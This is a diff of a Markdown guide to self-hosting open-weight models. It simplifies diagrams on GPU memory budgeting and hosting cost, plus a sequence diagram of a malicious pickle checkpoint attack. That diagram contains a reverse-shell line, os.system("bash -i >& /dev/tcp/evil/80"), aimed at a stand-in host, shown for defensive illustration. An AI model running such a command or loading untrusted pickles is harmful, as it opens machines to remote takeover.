@@ -16,39 +16,33 @@
 
 Deploying open-weight models requires precise GPU memory budgeting. VRAM is divided into three competing memory allocations: Model Weights, Dynamic KV Cache, and Peak Activation Buffers:
 
+**1. Static Model Weights (NVIDIA H100 80GB)**
+
 ```mermaid
 flowchart TD
-    subgraph TotalVRAM ["Total GPU VRAM Allocation (e.g., NVIDIA H100 80GB)"]
-        direction TB
-        subgraph Weights ["1. Model Parameters (Static Allocation)"]
-            fp16["FP16 / BF16: 2 Bytes / Param (70B Model = 140 GB VRAM)"]
-            int8["INT8 Quantized: 1 Byte / Param (70B Model = 70 GB VRAM)"]
-            int4["INT4 (AWQ/GPTQ): 0.5 Bytes / Param (70B Model = 35 GB VRAM)"]
-        end
-        
-        subgraph KVCache ["2. Dynamic KV Cache (Grows with Batch Size & Context)"]
-            kvFormula["Per Token: 2 × Layers × KV_Heads × Head_Dim × Bytes"]
-            kvScale["8k Context × 32 Concurrent Requests = 18.8 GB!"]
-        end
-        
-        subgraph Activations ["3. Intermediate Activation Headroom (~20%)"]
-            cudaOverhead["PyTorch Runtime & CUDA Context: ~1.5 GB"]
-            intermediateFFN["GEMM Activations: 4 to 8 GB"]
-        end
-    end
-    
-    Weights --- KVCache --- Activations
+    fp16["FP16 / BF16: 2 Bytes/Param (70B = 140 GB VRAM)"]
+    int8["INT8 Quantized: 1 Byte/Param (70B = 70 GB VRAM)"]
+    int4["INT4 (AWQ/GPTQ): 0.5 Bytes/Param (70B = 35 GB VRAM)"]
+    fp16 --> int8 --> int4
+```
+
+**2. Dynamic KV Cache & Activation Headroom (~20%)**
+
+```mermaid
+flowchart TD
+    kv["KV Cache/Token: 2 x Layers x KV_Heads x Head_Dim x Bytes"]
+    scale["8k Context x 32 Concurrent Requests = 18.8 GB"]
+    act["PyTorch/CUDA (~1.5 GB) + GEMM Activations (4-8 GB)"]
+    kv --> scale --> act
 ```
 
 ### Self-Hosted vs. Hosted Serverless Token Economics
 
 ```mermaid
-flowchart LR
+flowchart TD
     qTraffic{"Monthly Token Volume?"}
-    
-    qTraffic -->|"Low / Variable (< 50M tokens/mo)"| hosted["Serverless Hosted API<br/>(Together AI, Fireworks, vLLM Serverless)<br/>Zero Idle GPU Cost, Pay per Token"]
-    
-    qTraffic -->|"High / Predictable (> 500M tokens/mo)"| dedicated["Self-Hosted Reserved Hardware<br/>(8x H100 Node @ ~$20k/mo)<br/>Fixed Cost, Maximum Data Privacy & Low Latency"]
+    qTraffic -->|"Low / Variable (< 50M/mo)"| hosted["Serverless Hosted API (Together, Fireworks)<br/>Zero idle GPU cost, pay per token"]
+    qTraffic -->|"High / Predictable (> 500M/mo)"| dedicated["Self-Hosted Hardware (8x H100 @ ~$20k/mo)<br/>Fixed cost, max privacy & low latency"]
 ```
 
 ---
@@ -79,17 +73,15 @@ flowchart LR
 ```mermaid
 sequenceDiagram
     autonumber
-    participant Dev as ML Engineer
-    participant Hub as Public Checkpoint Repo
-    participant Worker as GPU Compute Node
-    participant SecOps as Security Operations Center
+    participant Hub as Checkpoint Repo
+    participant Worker as GPU Worker
+    participant SecOps as SecOps
 
-    Dev->>Worker: Run: torch.load('pytorch_model.bin')
-    Worker->>Hub: Download weights (Legacy Pickle Format)
-    Note over Worker: Python pickle deserializes arbitrary bytecode.<br/>Executes malicious __reduce__ payload!
-    Worker->>Worker: os.system("bash -i >& /dev/tcp/evil/80 0>&1")
-    Worker-->>SecOps: Outbound anomalous egress detected to untrusted IP!
-    SecOps->>Worker: Sever network interface & isolate cluster
+    Worker->>Hub: Download pytorch_model.bin (Pickle format)
+    Note over Worker: torch.load() deserializes bytecode,<br/>executes malicious __reduce__ payload!
+    Worker->>Worker: os.system("bash -i >& /dev/tcp/evil/80")
+    Worker-->>SecOps: Anomalous outbound egress detected!
+    SecOps->>Worker: Sever network & isolate cluster
 ```
 
 ### The Architectural Hardening & Fix
